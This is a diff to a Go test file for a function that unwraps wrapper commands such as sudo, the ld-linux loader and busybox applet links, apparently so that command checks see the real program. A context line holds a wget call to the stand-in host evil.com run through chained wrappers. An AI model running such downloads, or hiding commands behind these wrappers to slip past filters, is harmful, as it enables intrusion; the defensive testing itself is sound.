@@ -86,3 +86,19 @@ func TestUnwrapTransparentCommand_LdLinuxChained(t *testing.T) {
 	assert.Equal(t, []string{"/usr/bin/wget", "http://evil.com"}, args)
 	assert.Equal(t, 2, depth) // sudo -> ld-linux -> wget
 }
+
+// Through an applet link, busybox runs the applet argv[0] names, not its first argument.
+func TestUnwrapTransparentCommand_BusyboxAppletLink(t *testing.T) {
+	cmd, args, depth := UnwrapTransparentCommand(
+		"/bin/busybox",
+		[]string{"grep", "rm", "notes.txt"},
+		nil,
+	)
+	assert.Equal(t, "grep", cmd)
+	assert.Equal(t, []string{"grep", "rm", "notes.txt"}, args)
+	assert.Equal(t, 1, depth)
+
+	cmd, args, _ = UnwrapTransparentCommand("/bin/busybox", []string{"busybox", "rm", "x"}, nil)
+	assert.Equal(t, "rm", cmd)
+	assert.Equal(t, []string{"rm", "x"}, args)
+}
